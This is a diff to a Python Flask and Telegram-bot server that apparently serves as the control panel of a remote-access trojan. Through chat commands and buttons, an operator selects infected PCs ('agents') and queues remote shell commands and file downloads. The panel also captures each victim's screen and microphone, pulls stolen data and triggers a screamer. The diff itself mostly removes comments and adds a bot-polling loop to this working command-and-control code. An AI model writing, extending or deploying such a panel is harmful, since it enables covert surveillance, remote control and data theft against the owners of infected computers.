@@ -17,7 +17,6 @@ ADMIN_ID = 1808166954
 bot = telebot.TeleBot(BOT_TOKEN)
 
 def is_admin(msg): return msg.from_user.id == ADMIN_ID
-
 def auth(req): return req.headers.get("X-Token") == TOKEN or req.args.get("token") == TOKEN
 
 @app.route("/api/register", methods=["POST"])
@@ -103,7 +102,6 @@ def start(message):
     markup.add("📋 Список ПК", "🔄 Оновити")
     bot.send_message(message.chat.id, "Сутенер на зв'язку. Обирай дію:", reply_markup=markup)
 
-# Обробка текстових команд прямо з чату
 @bot.message_handler(func=lambda msg: msg.text.startswith('shell:') or msg.text.startswith('dl:'))
 def handle_direct_cmd(message):
     if not is_admin(message): return
@@ -111,7 +109,6 @@ def handle_direct_cmd(message):
     if not aid:
         bot.send_message(message.chat.id, "Спочатку вибери агента через '📋 Список ПК'")
         return
-    
     with LOCK:
         if aid in AGENTS: AGENTS[aid]["queue"].append(message.text)
     bot.send_message(message.chat.id, f"Команду відправлено агенту.")
@@ -144,7 +141,7 @@ def agent_menu(call):
     markup.add(types.InlineKeyboardButton("🖥 Екран", callback_data=f"scr_{aid}"), types.InlineKeyboardButton("🎤 Мікрофон", callback_data=f"mic_{aid}"))
     markup.add(types.InlineKeyboardButton("📦 Злити дані", callback_data=f"loot_{aid}"), types.InlineKeyboardButton("💀 Скрімер", callback_data=f"scream_{aid}"))
     markup.add(types.InlineKeyboardButton("💻 Shell", callback_data=f"sh_{aid}"))
-    bot.edit_message_text(f"Обрано агента {aid[:8]}...\nТепер можеш писати команди прямо в чат (наприклад: shell:whoami або dl:C:\\file.txt)", call.message.chat.id, call.message.message_id, reply_markup=markup)
+    bot.edit_message_text(f"Обрано агента {aid[:8]}...\nТепер можеш писати команди прямо в чат (наприклад: shell:whoami)", call.message.chat.id, call.message.message_id, reply_markup=markup)
 
 @bot.callback_query_handler(func=lambda call: call.data.startswith(("scr_", "mic_", "loot_", "scream_")))
 def action_handler(call):
@@ -175,7 +172,6 @@ def send_stream(aid):
             except: pass
     with LOCK: AGENTS[aid]["queue"].append("stream_stop:")
 
-# --- ФОНОВИЙ ПОТІК ДЛЯ РЕЗУЛЬТАТІВ ---
 def result_poller():
     while True:
         with LOCK: agents = list(AGENTS.keys())
@@ -226,6 +222,18 @@ def result_poller():
         time.sleep(2)
 
 threading.Thread(target=result_poller, daemon=True).start()
+
+# --- ЗАПУСК БОТА З ЛОГАМИ ---
+def run_bot():
+    print("BOT POLLING STARTED...")
+    while True:
+        try:
+            bot.polling(none_stop=True, timeout=60)
+        except Exception as e:
+            print(f"BOT ERROR: {e}")
+            time.sleep(5)
+
+threading.Thread(target=run_bot, daemon=True).start()
 
 if __name__ == "__main__":
     app.run(host="0.0.0.0", port=int(os.environ.get("PORT", 5000)))
